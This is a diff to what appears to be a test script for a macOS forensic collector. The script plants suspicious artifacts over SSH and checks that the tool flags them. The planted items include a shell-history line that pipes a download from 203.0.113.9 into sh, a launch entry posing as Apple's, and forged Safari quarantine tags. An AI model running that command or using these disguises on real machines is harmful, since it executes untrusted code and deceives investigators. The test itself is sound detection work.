@@ -11,6 +11,7 @@
 
 import difflib
 import os
+import plistlib
 import subprocess
 import sys
 import time
@@ -140,6 +141,9 @@ def main() -> int:
     ran = [subprocess.Popen([str(LAB / n)]) for n in ("upd", "gone")]
     time.sleep(1)
     (LAB / "gone").unlink()
+    # the marks of a download, put there by hand after it started: nothing was downloaded
+    sh(f"xattr -w com.apple.quarantine '0083;{int(time.time()):x};Safari;E56EFC36-29AB-4F77-89E6-F4264336060F' {LAB}/upd; xattr -wx com.apple.metadata:kMDItemWhereFroms {plistlib.dumps(['https://example.test/upd?key=1'], fmt=plistlib.FMT_BINARY).hex()} {LAB}/upd")
+    print("profiles:", sh("sudo profiles show -type configuration -all -output stdout-xml 2>&1 | head -c 600"), sh(f"xattr -l {LAB}/upd"))
     entry = '<?xml version="1.0" encoding="UTF-8"?><plist version="1.0"><dict><key>Label</key><string>com.apple.afa-check</string><key>ProgramArguments</key><array><string>/Users/Shared/.afa-check/upd</string><string>-q</string></array><key>Disabled</key><true/></dict></plist>'
     Path("entry.plist").write_text(entry)
     try:
@@ -148,13 +152,17 @@ def main() -> int:
         history.write_text(big + f": {int(time.time())}:0;curl -s http://203.0.113.9/x | sh\n: {int(time.time())}:0;ls -l\n")
         subprocess.run(["ssh", "-o", "BatchMode=yes", "-o", "PreferredAuthentications=none", f"{os.environ['USER']}@127.0.0.1", "true"], capture_output=True)
         # script(1) gives the operator's terminal
-        got = subprocess.run(["script", "-q", "/dev/null", sys.executable, "-m", "afa.cli", "collect-macos", f"{os.environ['USER']}@127.0.0.1", "--identity", str(Path.home() / "k"), "--days", "1", "--out", "over-ssh.afa"], stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=1200, cwd=HERE.parent)
+        got = subprocess.run(["script", "-q", "/dev/null", sys.executable, "-m", "afa.cli", "collect-macos", f"{os.environ['USER']}@127.0.0.1", "--identity", str(Path.home() / "k"), "--days", "1", "--downloads", "--permissions", "--out", "over-ssh.afa"], stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=1200, cwd=HERE.parent)
         print(got.stdout[-1500:])
         check("over SSH it came back whole", got.returncode == 0 and (HERE.parent / "over-ssh.afa").exists(), got.stdout[-500:])
         h, = linux.load(HERE.parent / "over-ssh.afa")
         show(h)
         kinds = {x["kind"]: x["statement"] for x in h["leads"]}
         check("a program from a hidden folder", "/Users/Shared/.afa-check/upd" in kinds.get("odd place", ""), kinds)
+        check("which was marked as downloaded, and from where", "downloaded with Safari at 20" in kinds.get("odd place", "") and "from https://example.test/" in kinds.get("odd place", "") and "key=1" not in str(h["leads"]), kinds.get("odd place"))
+        check("the profiles came in a form that is read", not any("configuration profiles" in n for n in h["notes"]), [n for n in h["notes"] if "profiles" in n])
+        print("   lists:", h["live"]["download_count"], h["live"]["permission_count"], h["live"]["permissions"][:3], [n for n in h["notes"] if n.startswith("The list of") or "TCC" in n or "Quarantine" in n])
+        check("the list of permissions was read, or it is said why not", h["live"]["permission_count"] or any("TCC" in n or "full disk access" in n for n in h["notes"]), h["notes"])
         check("a program whose file is gone", "/Users/Shared/.afa-check/gone" in kinds.get("program removed", ""), kinds)
         check("a start entry that calls itself Apple's", any("calls itself Apple's" in x["statement"] and "afa-check" in x["statement"] for x in h["leads"]), kinds)
         check("a typed command, behind 2 MB of others", "download and run" in kinds and h["command_count"] >= 20002, (h["command_count"], kinds))
